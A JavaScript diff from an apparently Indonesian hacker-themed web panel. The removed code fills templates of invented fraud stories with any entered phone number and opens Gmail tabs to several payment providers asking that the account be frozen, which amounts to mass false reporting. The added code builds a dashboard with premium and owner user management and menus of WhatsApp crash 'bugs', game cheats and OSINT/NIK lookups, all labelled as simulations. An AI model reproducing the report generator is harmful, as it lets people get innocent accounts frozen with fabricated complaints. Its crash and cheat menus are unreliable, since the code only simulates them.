-          'Saya ingin mengadukan akun ' + P + ' nomor ' + p + ' atas penipuan titip investasi kripto sebesar Rp15.000.000.\n\n' +
-          'Pelaku menjanjikan profit tetap dari trading. Saya transfer ke nomor ' + p + ' dan diberi akses akun investasi. Ternyata akun fiktif. Setelah dana masuk, pelaku menghilang dan akun tak bisa diakses.\n\n' +
-          'Saya mohon:\n1. Akun ' + p + ' dibekukan.\n2. Dana saya dikembalikan.\n3. Koordinasi dengan otoritas terkait.\n\n' +
-          'Bukti: chat, transfer, dan tangkapan akun investasi.';
-
-      case 't11':
-        return 'Kepada ' + P + ',\n\n' +
-          'Saya melaporkan nomor ' + p + ' dengan modus kurir paket. Kerugian saya Rp1.200.000.\n\n' +
-          'Pelaku mengaku kurir dan bilang paket saya tertahan di bea cukai. Saya diminta transfer biaya bea cukai ke nomor ' + p + '. Setelah transfer, paket tak pernah ada dan nomor pelaku mati.\n\n' +
-          'Mohon akun ' + p + ' dibekukan dan dana saya dikembalikan.\n\nHormat saya,\n[Pelapor]';
-
-      case 't12':
-        return 'Kepada Tim Bantuan ' + P + ',\n\n' +
-          'Saya melaporkan akun ' + p + ' karena mengumpulkan donasi bencana palsu. Saya tertipu Rp2.000.000.\n\n' +
-          'Pelaku menyebar pamflet donasi lewat WhatsApp dan media sosial. Saya ikut membantu dan transfer ke nomor ' + p + '. Setelah dicek, tak ada lembaga resmi yang menaungi penggalangan itu. Pelaku tak bisa dihubungi.\n\n' +
-          'Saya minta:\n- Akun ' + p + ' dibekukan.\n- Dana saya dikembalikan.\n- Pelaku ditindak karena menyalahgunakan donasi.\n\n' +
-          'Bukti: pamflet, chat, dan transfer.';
-
-      case 't13':
-        return 'Halo Tim ' + P + ',\n\n' +
-          'Saya korban penipuan jual beli hewan peliharaan dengan kerugian Rp3.000.000. Pelaku memakai nomor ' + p + '.\n\n' +
-          'Pelaku menawarkan hewan dengan foto dan video meyakinkan. Saya transfer penuh ke nomor ' + p + '. Setelah itu hewan tak pernah dikirim dan nomor saya diblokir.\n\n' +
-          'Mohon akun ' + p + ' dibekukan dan dana saya dikembalikan.\n\nTerima kasih.';
-
-      case 't14':
-        return 'Kepada Tim Bantuan ' + P + ',\n\n' +
-          'Saya melaporkan akun ' + p + ' dengan modus transfer salah rekening. Kerugian saya Rp2.500.000.\n\n' +
-          'Pelaku mengaku salah transfer ke akun saya dan minta dikembalikan ke nomor ' + p + '. Karena kasihan, saya kembalikan. Beberapa hari kemudian dana awal itu ditarik kembali lewat sengketa, sehingga saya rugi.\n\n' +
-          'Saya mohon akun ' + p + ' dibekukan dan dana saya dikembalikan.\n\nBukti: chat dan transfer.';
-
-      case 't15':
-        return 'Kepada ' + P + ',\n\n' +
-          'Saya melaporkan nomor ' + p + ' atas penipuan top up game sebesar Rp800.000.\n\n' +
-          'Pelaku menawarkan top up diamond murah lewat WhatsApp. Saya transfer ke nomor ' + p + ', tetapi item game tak pernah masuk. Pelaku memblokir saya setelah pembayaran.\n\n' +
-          'Mohon akun ' + p + ' dibekukan dan dana saya dikembalikan.\n\nSalam,\n[Pelapor]';
-
-      case 't16':
-        return 'Kepada Tim Bantuan ' + P + ',\n\n' +
-          'Saya melaporkan akun ' + p + ' karena menipu lewat arisan online. Kerugian saya Rp7.000.000.\n\n' +
-          'Saya bergabung di grup arisan yang dikelola pelaku. Saya setor ke nomor ' + p + ' selama beberapa putaran. Saat giliran saya menerima, pelaku menghilang dan grup dibubarkan.\n\n' +
-          'Saya mohon:\n1. Akun ' + p + ' dibekukan.\n2. Dana saya dikembalikan.\n3. Pelaku ditindak.\n\n' +
-          'Bukti: grup, transfer, dan aturan arisan.';
-
-      case 't17':
-        return 'Halo ' + P + ',\n\n' +
-          'Saya melaporkan nomor ' + p + ' terkait sewa mobil fiktif dengan kerugian Rp4.500.000.\n\n' +
-          'Pelaku menawarkan sewa mobil di media sosial. Saya diminta DP ke nomor ' + p + '. Pada hari yang dijanjikan, mobil tak datang dan nomor saya diblokir.\n\n' +
-          'Mohon akun ' + p + ' dibekukan dan dana saya dikembalikan.\n\nTerima kasih.';
-
-      case 't18':
-        return 'Kepada Tim Bantuan ' + P + ',\n\n' +
-          'Saya ingin melaporkan akun ' + p + ' atas penipuan les privat fiktif sebesar Rp1.800.000.\n\n' +
-          'Pelaku menawarkan les privat lewat WhatsApp dan minta bayar paket di awal ke nomor ' + p + '. Setelah transfer, pengajar tak pernah hadir dan pelaku menghilang.\n\n' +
-          'Saya mohon akun ' + p + ' dibekukan dan dana saya dikembalikan.\n\nBukti: chat, transfer, dan brosur les.';
-
-      case 't19':
-        return 'LAPORAN SKEMA PONZI\n\nKepada Tim ' + P + ',\n\n' +
-          'Saya melaporkan akun ' + p + ' karena menjalankan skema ponzi. Kerugian saya Rp20.000.000.\n\n' +
-          'Pelaku menawarkan investasi untung tak wajar dengan rekrutmen berjenjang. Saya setor ke nomor ' + p + ' dan merekrut anggota. Setelah beberapa bulan, pembayaran berhenti dan pelaku kabur.\n\n' +
-          'Mohon:\n- Akun ' + p + ' dibekukan permanen.\n- Dana saya dikembalikan.\n- Koordinasi dengan pihak berwenang.\n\n' +
-          'Bukti: chat, transfer, dan skema ponzi.';
-
-      case 't20':
-        return 'Kepada ' + P + ',\n\n' +
-          'Saya melaporkan nomor ' + p + ' atas penipuan endorse produk sebesar Rp2.200.000.\n\n' +
-          'Pelaku mengaku brand dan menawarkan kerja sama endorse. Saya diminta transfer biaya kerja sama dan ongkir sampel ke nomor ' + p + '. Setelah transfer, produk tak dikirim dan nomor saya diblokir.\n\n' +
-          'Mohon akun ' + p + ' dibekukan dan dana saya dikembalikan.\n\nHormat saya,\n[Pelapor]';
-
-      case 't21':
-        return 'LAPORAN PEMBEKUAN AKUN\n\nKepada Tim ' + P + ',\n\n' +
-          'Saya melaporkan akun ' + P + ' dengan nomor ' + p + ' atas dugaan penipuan dan memohon pembekuan akun secara permanen.\n\n' +
-          'Pelaku menghubungi saya melalui WhatsApp dan berpura-pura sebagai pihak resmi. Saya diminta melakukan verifikasi dengan mentransfer sejumlah dana ke nomor ' + p + '. Setelah saya patuhi, akun saya justru dinonaktifkan sementara dan dana saya raib.\n\n' +
-          'Saya mohon:\n1. Pembekuan akun ' + p + ' secara permanen.\n2. Penyelidikan internal terkait aliran dana.\n3. Pengembalian dana saya.\n\n' +
-          'Bukti: screenshot percakapan dan bukti transfer.';
-
-      case 't22':
-        return 'Kepada Tim ' + P + ',\n\n' +
-          'Saya melaporkan akun ' + p + ' karena menipu saya melalui jasa review palsu dengan kerugian Rp1.000.000.\n\n' +
-          'Pelaku menjanjikan ulasan positif dan peningkatan rating toko online saya. Saya transfer biaya jasa ke nomor ' + p + '. Namun, setelah pembayaran, pelaku tidak mengerjakan pesanan dan memblokir kontak saya.\n\n' +
-          'Mohon akun ' + p + ' dibekukan dan dana saya dikembalikan.';
-
-      case 't23':
-        return 'LAPORAN TIKET TRAVEL FIKTIF\n\nKepada ' + P + ',\n\n' +
-          'Saya melaporkan nomor ' + p + ' atas penipuan tiket travel dengan kerugian Rp3.200.000.\n\n' +
-          'Saya memesan tiket pesawat melalui pelaku yang mengaku agen resmi. Saya transfer penuh ke nomor ' + p + '. Saat saya cek di maskapai, kode booking yang diberikan palsu dan pelaku tidak bisa dihubungi.\n\n' +
-          'Mohon akun ' + p + ' dibekukan dan dana saya dikembalikan.';
-
-      case 't24':
-        return 'Kepada ' + P + ',\n\n' +
-          'Saya ingin melaporkan akun ' + p + ' karena memalsukan donasi untuk anak yatim. Kerugian saya Rp1.500.000.\n\n' +
-          'Pelaku mengirim pesan berantai berisi foto anak-anak dan meminta sumbangan ke nomor ' + p + '. Setelah saya transfer, saya mencoba menghubungi panti asuhan terkait dan ternyata donasi tersebut fiktif.\n\n' +
-          'Saya mohon akun ' + p + ' dibekukan karena menyalahgunakan kebaikan orang.';
-
-      case 't25':
-        return 'Kepada Tim ' + P + ',\n\n' +
-          'Saya melaporkan nomor ' + p + ' atas penipuan pinjaman online cepat cair. Kerugian saya Rp4.000.000.\n\n' +
-          'Pelaku menjanjikan pinjaman tanpa jaminan dan meminta saya mentransfer biaya asuransi ke nomor ' + p + '. Setelah pembayaran, pinjaman tidak pernah dicairkan dan data saya disalahgunakan untuk pinjaman lain.\n\n' +
-          'Mohon akun ' + p + ' dibekukan dan dana saya dikembalikan.';
-
-      default:
-        return 'Hi, Saya melaporkan akun (' + p + ') Telah menipu saya dengan nominal kerugian sebesar (Rp 2.000.000) Awal mula akun tersebut  telah menghubungi saya lewat aplikasi WhatsApp dan Menawarkan sebuah akun game dengan harga murah akan tetapi akun tersebut meminta transfer terlebih dahulu. Setelah saya transfer akun WhatsApp saya di blokir dan saya mengalami kerugian sebesar (Rp 2.000.000) Mohon kepada pihak ' + P.toLowerCase() + ' untuk membekukan akun penipu tersebut secara permanen dan mohon kembalikan saldo saya. Terimakasih';
+    } else {
+      $("#error").textContent = "ACCESS DENIED / INVALID CREDENTIALS";
     }
+  };
+
+  window.logout = function(){
+    session.loggedIn = false;
+    session.username = "";
+    session.isAdmin = false;
+    $("#dashboard").classList.add("hidden");
+    $("#loginScreen").classList.remove("hidden");
+    $("#username").value = "";
+    $("#password").value = "";
+    $("#error").textContent = "";
+    $("#tabAdminBtn").classList.add("hidden");
+    goTab("home");
+    toast("LOGGED OUT","warn");
+  };
+
+  // enter to login
+  $("#password").addEventListener("keydown",function(e){if(e.key==="Enter")login()});
+  $("#username").addEventListener("keydown",function(e){if(e.key==="Enter")$("#password").focus()});
+
+  /* ---------- tab navigation ---------- */
+  function goTab(tab){
+    // Block admin tab for non-admin
+    if(tab === "admin" && !session.isAdmin) return;
+    $$(".tab").forEach(function(t){t.classList.toggle("active",t.getAttribute("data-tab")===tab)});
+    $$(".tab-page").forEach(function(p){p.classList.add("hidden")});
+    var el = $("#tab-"+tab);
+    if(el) el.classList.remove("hidden");
+    window.scrollTo({top:0,behavior:"smooth"});
+    if(tab==="chat"){clearUnread();renderChat()}
+    if(tab==="admin"){renderAdmin()}
   }
-
-  function refreshMessage(force) {
-    if (force || !phoneEdited) {
-      var payName = selected ? selected.name : 'DANA';
-      messageInput.value = buildMessage(templateSel.value, phoneInput.value, payName);
-    }
-    updateCounters();
-  }
-
-  function updateCounters() {
-    phoneCount.textContent = phoneInput.value.length + ' / 13';
-    msgCount.textContent = messageInput.value.length + ' KARAKTER';
-  }
-
-  templateSel.addEventListener('change', function () {
-    phoneEdited = false;
-    refreshMessage(true);
-    toast('info', 'Format: ' + templateSel.options[templateSel.selectedIndex].text);
-  });
-
-  phoneInput.addEventListener('input', function () {
-    fieldPhone.classList.remove('invalid');
-    var v = phoneInput.value.replace(/\D/g, '');
-    if (phoneInput.value !== v) phoneInput.value = v;
-    refreshMessage(false);
-  });
-
-  messageInput.addEventListener('input', function () {
-    phoneEdited = true;
-    fieldMessage.classList.remove('invalid');
-    updateCounters();
-  });
-
-  refreshMessage(true);
-
-  /* =========================================================
-     VALIDATION
-     ========================================================= */
-  function validate() {
-    var ok = true;
-    var phone = phoneInput.value.trim();
-    var body = messageInput.value.trim();
-
-    fieldPhone.classList.remove('invalid');
-    fieldMessage.classList.remove('invalid');
-
-    if (!/^0?8\d{7,12}$/.test(phone)) {
-      fieldPhone.classList.add('invalid');
-      toast('error', 'Nomor tidak valid.');
-      ok = false;
-    }
-    if (body.length < 20) {
-      fieldMessage.classList.add('invalid');
-      toast('error', 'Isi laporan terlalu pendek.');
-      ok = false;
-    }
-    return ok ? body : null;
-  }
-
-  /* =========================================================
-     GMAIL
-     ========================================================= */
-  function openGmail(to, subject, body) {
-    var url = 'https://mail.google.com/mail/?view=cm&fs=1' +
-      '&to=' + encodeURIComponent(to) +
-      '&su=' + encodeURIComponent(subject) +
-      '&body=' + encodeURIComponent(body);
-    window.open(url, '_blank', 'noopener');
-  }
-
-  /* =========================================================
-     MODAL
-     ========================================================= */
-  var scrim = document.getElementById('scrim');
-  var modalBody = document.getElementById('modalBody');
-  var modalOk = document.getElementById('modalOk');
-  var modalCancel = document.getElementById('modalCancel');
-  var pendingAction = null;
-
-  function openModal(html, onOk) {
-    modalBody.innerHTML = html;
-    pendingAction = onOk;
-    scrim.classList.add('open');
-    document.body.style.overflow = 'hidden';
-  }
-  function closeModal() {
-    scrim.classList.remove('open');
-    document.body.style.overflow = '';
-    pendingAction = null;
-  }
-  modalCancel.addEventListener('click', closeModal);
-  scrim.addEventListener('click', function (e) { if (e.target === scrim) closeModal(); });
-  document.addEventListener('keydown', function (e) {
-    if (e.key === 'Escape' && scrim.classList.contains('open')) closeModal();
-  });
-  modalOk.addEventListener('click', function () {
-    if (!pendingAction) return closeModal();
-    var fn = pendingAction;
-    pendingAction = null;
-    closeModal();
-    fn();
+  $("#tabs").addEventListener("click",function(e){
+    var b = e.target.closest("[data-tab]");
+    if(b) goTab(b.getAttribute("data-tab"));
   });
 
   /* =========================================================
-     BUTTON LOADING
+     ADMIN STATE & LOGIC
      ========================================================= */
-  function setLoading(btn, on) {
-    if (on) { btn.classList.add('loading'); btn.disabled = true; }
-    else { btn.classList.remove('loading'); btn.disabled = false; }
+  // User database — disimpan di memori (reset on reload)
+  var db = {
+    users: [] // {username, role: "premium"|"owner", added, duration, note}
+  };
+
+  // Seed contoh supaya kelihatan
+  db.users.push({username:"villainuser_01", role:"premium", added: todayDate(), duration:"30 HARI", note:""});
+  db.users.push({username:"riko", role:"premium", added: todayDate(), duration:"7 HARI", note:""});
+  db.users.push({username:"shadowroot", role:"owner", added: todayDate(), duration:"PERMANENT", note:"founder"});
+
+  function adminLog(msg, type){
+    var logs = $("#adminLogs");
+    if(!logs) return;
+    var line = document.createElement("div");
+    line.className = "log " + (type||"");
+    line.textContent = "[ADMIN] [" + nowTime() + "] " + msg;
+    logs.appendChild(line);
+    logs.scrollTop = logs.scrollHeight;
   }
 
-  /* =========================================================
-     KIRIM KE SEMUA EMAIL PAYMENT TERPILIH
-     ========================================================= */
-  btnSend.addEventListener('click', function () {
-    var body = validate();
-    if (!body) return;
+  function findUser(name){
+    name = name.toLowerCase();
+    return db.users.filter(function(u){return u.username.toLowerCase()===name})[0] || null;
+  }
 
-    if (!selected || !selected.emails.length) {
-      toast('error', 'Tidak ada alamat email tujuan.');
+  function renderAdmin(){
+    // Stats
+    var prem = db.users.filter(function(u){return u.role==="premium"});
+    var own = db.users.filter(function(u){return u.role==="owner"});
+    $("#statPremiumCount").textContent = String(prem.length).padStart(2,"0");
+    $("#statOwnerCount").textContent = String(own.length).padStart(2,"0");
+    $("#statTotalCount").textContent = String(db.users.length).padStart(2,"0");
+    $("#userCount").textContent = db.users.length + " USERS";
+
+    // Table
+    var wrap = $("#userTableWrap");
+    if(db.users.length === 0){
+      wrap.innerHTML = '<div class="empty-state">NO USERS — DATABASE EMPTY</div>';
       return;
     }
+    var rows = db.users.map(function(u){
+      var roleClass = u.role === "owner" ? "tag gold" : "tag";
+      var roleLabel = u.role === "owner" ? "OWNER" : "PREMIUM";
+      return '<tr>'+
+        '<td>'+esc(u.username)+'</td>'+
+        '<td><span class="'+roleClass+'">'+roleLabel+'</span></td>'+
+        '<td>'+esc(u.duration || "—")+'</td>'+
+        '<td style="color:var(--muted);font-size:10px">'+esc(u.added)+'</td>'+
+        '<td>'+
+          '<div class="row-actions">'+
+            (u.role==="premium" ? '<button class="promote" data-promote="'+esc(u.username)+'">↑ OWNER</button>' : '')+
+            '<button data-delete="'+esc(u.username)+'">× DEL</button>'+
+          '</div>'+
+        '</td>'+
+      '</tr>';
+    }).join("");
+    wrap.innerHTML = '<table class="user-table">'+
+      '<thead><tr><th>USERNAME</th><th>ROLE</th><th>DURATION</th><th>ADDED</th><th>ACTIONS</th></tr></thead>'+
+      '<tbody>'+rows+'</tbody></table>';
+  }
 
-    var listHtml = '<ul>' + selected.emails.map(function (e) {
-      return '<li>' + e + '</li>';
-    }).join('') + '</ul>';
-
-    openModal(
-      'Kirim laporan ke <b>' + selected.name + '</b><br><br>' +
-      'Alamat tujuan:<br>' + listHtml +
-      '<br><span style="color:#8a8a8a">' + selected.emails.length + ' tab Gmail akan dibuka.</span>',
-      function () {
-        setLoading(btnSend, true);
-        setStatus('OPENING GMAIL');
-
-        var i = 0;
-        function next() {
-          if (i >= selected.emails.length) {
-            setLoading(btnSend, false);
-            setStatus('READY');
-            toast('success', 'Semua email ' + selected.name + ' dibuka.');
-            return;
-          }
-          var addr = selected.emails[i++];
-          openGmail(addr, 'Laporan Penipuan ' + selected.name, body);
-          toast('info', 'Tab: ' + addr);
-          setTimeout(next, 800);
-        }
-        next();
-      }
-    );
-  });
-
-  /* =========================================================
-     KIRIM KE SEMUA PAYMENT (9 alamat)
-     ========================================================= */
-  btnAll.addEventListener('click', function () {
-    var body = validate();
-    if (!body) return;
-
-    var all = [];
-    targetsEl.querySelectorAll('.target').forEach(function (el) {
-      var data = getTargetData(el);
-      data.emails.forEach(function (e) {
-        all.push({ pay: data.name, email: e });
-      });
-    });
-
-    var listHtml = '<ul>' + all.map(function (x) {
-      return '<li>' + x.pay + ' · ' + x.email + '</li>';
-    }).join('') + '</ul>';
-
-    openModal(
-      'Kirim laporan ke <b>semua payment</b>?<br><br>' +
-      'Alamat tujuan:<br>' + listHtml +
-      '<br><span style="color:#8a8a8a">' + all.length + ' tab Gmail akan dibuka.</span>',
-      function () {
-        setLoading(btnAll, true);
-        setStatus('OPENING ' + all.length + ' TABS');
-
-        var i = 0;
-        function next() {
-          if (i >= all.length) {
-            setLoading(btnAll, false);
-            setStatus('READY');
-            toast('success', 'Semua tab Gmail dibuka (' + all.length + ').');
-            return;
-          }
-          var x = all[i++];
-          var text = buildMessage(templateSel.value, phoneInput.value, x.pay);
-          openGmail(x.email, 'Laporan Penipuan ' + x.pay, text);
-          toast('info', 'Tab: ' + x.pay + ' · ' + x.email);
-          setTimeout(next, 800);
-        }
-        next();
-      }
-    );
-  });
-
-  /* =========================================================
-     BANNER FALLBACK
-     ========================================================= */
-  (function () {
-    var banner = document.getElementById('banner');
-    var img = document.getElementById('bannerImg');
-    var fallback = document.querySelector('.fallback-text');
-    if (!banner || !img || !fallback) return;
-    function fail() { 
-      img.style.display = 'none'; 
-      fallback.style.display = 'block'; 
+  // Add Premium
+  $("#btnAddPrem").addEventListener("click", function(){
+    if(!session.isAdmin) return;
+    var name = $("#premUsername").value.trim().toLowerCase();
+    var dur = $("#premDuration").value;
+    if(!name){ toast("USERNAME KOSONG","warn"); return; }
+    if(!/^[a-z0-9_]{3,24}$/.test(name)){ toast("USERNAME INVALID (3-24, a-z 0-9 _)","warn"); return; }
+    var existing = findUser(name);
+    var durLabel = dur === "9999" ? "PERMANENT" : dur + " HARI";
+    if(existing){
+      existing.role = "premium";
+      existing.duration = durLabel;
+      existing.added = todayDate();
+      toast("USER UPDATED → PREMIUM","gold");
+      adminLog("Updated "+name+" to PREMIUM ("+durLabel+")","warn");
+    } else {
+      db.users.push({username:name, role:"premium", added: todayDate(), duration: durLabel, note:""});
+      toast("PREMIUM ADDED: "+name,"gold");
+      adminLog("Added PREMIUM: "+name+" ("+durLabel+")","good");
     }
-    img.addEventListener('error', fail);
-    if (img.complete && img.naturalWidth === 0) fail();
-  })();
-
-  /* =========================================================
-     BACK TO TOP
-     ========================================================= */
-  var totop = document.getElementById('totop');
-  window.addEventListener('scroll', function () {
-    var y = window.scrollY || window.pageYOffset;
-    if (y > 400) totop.classList.add('show');
-    else totop.classList.remove('show');
-  }, { passive: true });
-  totop.addEventListener('click', function () {
-    window.scrollTo({ top: 0, behavior: reduced ? 'auto' : 'smooth' });
+    $("#premUsername").value = "";
+    renderAdmin();
   });
 
+  // Add Owner
+  $("#btnAddOwner").addEventListener("click", function(){
+    if(!session.isAdmin) return;
+    var name = $("#ownerUsername").value.trim().toLowerCase();
+    var note = $("#ownerNote").value.trim();
+    if(!name){ toast("USERNAME KOSONG","warn"); return; }
+    if(!/^[a-z0-9_]{3,24}$/.test(name)){ toast("USERNAME INVALID (3-24, a-z 0-9 _)","warn"); return; }
+    var existing = findUser(name);
+    if(existing){
+      existing.role = "owner";
+      existing.duration = "PERMANENT";
+      existing.note = note;
+      existing.added = todayDate();
+      toast("USER UPDATED → OWNER","gold");
+      adminLog("Promoted "+name+" to OWNER","warn");
+    } else {
+      db.users.push({username:name, role:"owner", added: todayDate(), duration:"PERMANENT", note:note});
+      toast("OWNER ADDED: "+name,"gold");
+      adminLog("Added OWNER: "+name, "good");
+    }
+    $("#ownerUsername").value = "";
+    $("#ownerNote").value = "";
+    renderAdmin();
+  });
+
+  // Delete User
+  $("#btnDelUser").addEventListener("click", function(){
+    if(!session.isAdmin) return;
+    var name = $("#delUsername").value.trim().toLowerCase();
+    var role = $("#delRole").value;
+    if(!name){ toast("USERNAME KOSONG","warn"); return; }
+    var user = findUser(name);
+    if(!user){ toast("USER TIDAK DITEMUKAN","warn"); return; }
+    if(user.role !== role){
+      toast("USER BUKAN "+role.toUpperCase(),"warn");
+      return;
+    }
+    db.users = db.users.filter(function(u){return u.username.toLowerCase() !== name});
+    toast("DELETED: "+name,"ok");
+    adminLog("Deleted "+role.toUpperCase()+": "+name,"bad");
+    $("#delUsername").value = "";
+    renderAdmin();
+  });
+
+  // Table action buttons (event delegation)
+  document.addEventListener("click", function(e){
+    var del = e.target.closest("[data-delete]");
+    if(del){
+      var name = del.getAttribute("data-delete");
+      var u = findUser(name);
+      if(u){
+        db.users = db.users.filter(function(x){return x.username.toLowerCase() !== name.toLowerCase()});
+        toast("DELETED: "+name,"ok");
+        adminLog("Deleted "+u.role.toUpperCase()+": "+name,"bad");
+        renderAdmin();
+      }
+      return;
+    }
+    var pro = e.target.closest("[data-promote]");
+    if(pro){
+      var name2 = pro.getAttribute("data-promote");
+      var u2 = findUser(name2);
+      if(u2){
+        u2.role = "owner";
+        u2.duration = "PERMANENT";
+        toast("PROMOTED → OWNER: "+name2,"gold");
+        adminLog("Promoted "+name2+" to OWNER","warn");
+        renderAdmin();
+      }
+    }
+  });
+
+  /* =========================================================
+     BUG MODES (Home tab)
+     ========================================================= */
+  var BUG_MODES_HOME = [
+    {mode:"BLANK", desc:"Visual blank effect"},
+    {mode:"DELAY SYSTEM", desc:"Timing simulation"},
+    {mode:"HARD BLANK", desc:"Transition effect"},
+    {mode:"COMBO", desc:"Combined animation"},
+    {mode:"FORCE CLOSE", desc:"Exit animation"}
+  ];
+  var selectedMode = "FORCE CLOSE";
+  (function renderHomeModes(){
+    var html = BUG_MODES_HOME.map(function(m){
+      return '<button class="mode'+(m.mode===selectedMode?' active':'')+'" data-mode="'+esc(m.mode)+'">'+
+        '<strong>'+esc(m.mode)+'</strong><small>'+esc(m.desc)+'</small></button>';
+    }).join("");
+    $("#bugModeGrid").innerHTML = html;
+  })();
+  $("#bugModeGrid").addEventListener("click", function(e){
+    if(running) return;
+    var b = e.target.closest(".mode");
+    if(!b) return;
+    $$("#bugModeGrid .mode").forEach(function(x){x.classList.remove("active")});
+    b.classList.add("active");
+    selectedMode = b.getAttribute("data-mode");
+  });
+
+  /* =========================================================
+     CHEAT & BUG (tab)
+     ========================================================= */
+  var CHEATS = [
+    {name:"AIM ASSIST", icon:"◎", note:"Preset sensitivitas lokal."},
+    {name:"AUTO HEADSHOT", icon:"⊙", note:"Kalibrasi target latihan."},
+    {name:"ESP", icon:"◉", note:"Overlay informasi latihan."},
+    {name:"FAKE LAG", icon:"≡", note:"Efek delay visual di UI."},
+    {name:"GRAPHICS CONFIG", icon:"⚙", note:"Preset grafis aplikasi."},
+    {name:"FPS BOOSTER", icon:"⚡", note:"Profil performa aplikasi."},
+    {name:"ANTI LAG", icon:"✦", note:"Optimasi cache aplikasi."}
+  ];
+  var BUGS = [
+    {name:"FORCE CLOSE SLOW", icon:"⏱"},
+    {name:"DELAY HARD INVISIBLE", icon:"◌"},
+    {name:"FORCE CLOSE CLICK ONE MSG", icon:"▸"},
+    {name:"CRASH UI ANDROID", icon:"⚠"},
+    {name:"BLANK X DELAY ONE MSG", icon:"□"},
+    {name:"DELAY X FREEZE CHAT", icon:"❄"},
+    {name:"DELAY INVISIBLE", icon:"◐"},
+    {name:"BUG GROUP", icon:"◫"},
+    {name:"CUSTOM BUG", icon:"⚙"}
+  ];
+  $("#cheatCount").textContent = CHEATS.length + " MODULES";
+  $("#bugCount").textContent = BUGS.length + " MENUS";
+
+  function modeCard(item, kind){
+    var note = item.note || "Simulasi UI";
+    return '<button class="mode '+kind+'-item" data-kind="'+kind+'" data-name="'+esc(item.name)+'" data-note="'+esc(note)+'">'+
+      '<strong style="display:flex;align-items:center;gap:6px"><span style="font-size:15px;color:var(--red2)">'+item.icon+'</span>'+esc(item.name)+'</strong>'+
+      '<small>'+esc(note)+'</small></button>';
+  }
+  $("#cheatGrid").innerHTML = CHEATS.map(function(c){return modeCard(c,"cheat")}).join("");
+  $("#bugGrid").innerHTML = BUGS.map(function(b){return modeCard({name:b.name,icon:b.icon,note:"Simulasi UI"}, "bug")}).join("");
+
+  function onModeToggle(btn){
+    var on = !btn.classList.contains("on");
+    btn.classList.toggle("on",on);
+    var name = btn.getAttribute("data-name");
+    var kind = btn.getAttribute("data-kind");
+    if(kind === "cheat"){
+      toast(on ? ("AKTIF · "+name) : ("NONAKTIF · "+name), on?"ok":"warn");
+    } else {
+      toast(on ? ("SIMULASI · "+name) : ("NONAKTIF · "+name), on?"warn":"ok");
+    }
+  }
+  $("#cheatGrid").addEventListener("click",function(e){var b=e.target.closest(".mode");if(b)onModeToggle(b)});
+  $("#bugGrid").addEventListener("click",function(e){var b=e.target.closest(".mode");if(b)onModeToggle(b)});
+
+  /* =========================================================
+     ULTIS
+     ========================================================= */
+  var ULTIS = [
+    {name:"OSINT TOOLS", icon:"🔍", desc:"Kumpulan tool investigasi terbuka", info:"Kumpulan tool OSINT untuk riset publik. Belum ada backend pada versi ini."},
+    {name:"NIK & DOMAIN LOOKUP", icon:"🆔", desc:"Cek format NIK & info domain publik", info:"Cek format NIK dan informasi domain publik (whois). Status: demo."},
+    {name:"NUMBER INSPECTOR", icon:"📱", desc:"Validasi format nomor & operator", info:"Validasi format nomor dan deteksi operator dari prefix. Status: demo."},
+    {name:"TIKTOK & IG DOWNLOADER", icon:"⬇", desc:"Unduh media publik (demo)", info:"Mengunduh media publik dari tautan. Status: demo, butuh backend."},
+    {name:"QR GENERATOR", icon:"▦", desc:"Buat QR dari teks atau link", info:"Membuat QR dari teks/link. Status: demo tampilan."},
+    {name:"CONVERTER TOOLS", icon:"↻", desc:"Konversi satuan & format", info:"Konverter satuan, warna, dan format file. Status: demo tampilan."},
+    {name:"TOOLS LAINNYA", icon:"+", desc:"Slot tool berikutnya", info:"Slot kosong untuk tool berikutnya. Masih dalam rencana."}
+  ];
+  $("#ultisList").innerHTML = ULTIS.map(function(u){
+    return '<button class="list-item" data-ultis="'+esc(u.name)+'" style="cursor:pointer;text-align:left;width:100%">'+
+      '<span class="mini" style="font-size:14px;background:#0c0c11;color:var(--red2);border:1px solid var(--red)">'+u.icon+'</span>'+
+      '<div class="lt"><strong>'+esc(u.name)+'</strong><span>'+esc(u.desc)+'</span></div>'+
+      '<span class="tag">OPEN</span></button>';
+  }).join("");
+  $("#ultisList").addEventListener("click",function(e){
+    var b = e.target.closest("[data-ultis]");
+    if(!b) return;
+    var name = b.getAttribute("data-ultis");
+    var item = ULTIS.filter(function(u){return u.name===name})[0];
+    if(!item) return;
+    openSheet(
+      '<h3><span class="s-ico">'+item.icon+'</span>'+esc(item.name)+'</h3>'+
+      '<p style="color:var(--muted);font-family:\'Share Tech Mono\',monospace;font-size:12px;line-height:1.7;letter-spacing:.5px">'+esc(item.info)+'</p>'+
+      '<div class="list-item" style="margin-top:14px"><span class="tag">DEMO</span>'+
+      '<div class="lt"><strong>BELUM TERSAMBUNG BACKEND</strong><span>Tool ini belum aktif sepenuhnya.</span></div></div>'+
+      '<button class="btn2" data-close style="margin-top:14px">MENGERTI</button>'
+    );
+  });
+
+  /* =========================================================
+     SHEET
+     ========================================================= */
+  var sheetWrap = $("#sheetWrap"), sheetContent = $("#sheetContent");
+  function openSheet(html){sheetContent.innerHTML = html; sheetWrap.classList.add("open")}
+  function closeSheet(){sheetWrap.classList.remove("open")}
+  sheetWrap.addEventListener("click",function(e){if(e.target.closest("[data-close]")) closeSheet()});
+  document.addEventListener("keydown",function(e){if(e.key==="Escape") closeSheet()});
+
+  /* =========================================================
+     BACKGROUND SERVICE
+     ========================================================= */
+  var svc = {on:false, t0:0, timer:null};
+  function fmtDur(ms){
+    var s = Math.floor(ms/1000);
+    var m = Math.floor(s/60);
+    return (m<10?"0":"")+m+":"+(s%60<10?"0":"")+(s%60);
+  }
+  function renderService(){
+    $("#svcState").textContent = svc.on ? "RUNNING" : "STOPPED";
+    $("#svcState").classList.toggle("on", svc.on);
+    $("#notifMock").classList.toggle("hidden", !svc.on);
+    $("#btnServiceText").textContent = svc.on ? "STOP SERVICE" : "START SERVICE";
+    $("#btnService").classList.toggle("danger", svc.on);
+    $("#engineStatus").textContent = svc.on ? "BUSY" : "READY";
+    if(svc.on) $("#notifText").textContent = "Service berjalan · " + fmtDur(Date.now() - svc.t0);
+  }
+  $("#btnService").addEventListener("click",function(){
+    svc.on = !svc.on;
+    if(svc.on){
+      svc.t0 = Date.now();
+      clearInterval(svc.timer);
+      svc.timer = setInterval(function(){
+        if(svc.on) $("#notifText").textContent = "Service berjalan · " + fmtDur(Date.now() - svc.t0);
+      },1000);
+      toast("SERVICE STARTED","ok");
+    } else {
+      clearInterval(svc.timer);
+      toast("SERVICE STOPPED","warn");
+    }
+    renderService();
+  });
+  renderService();
+
+  /* =========================================================
+     RUN SIMULATION
+     ========================================================= */
+  var running = false;
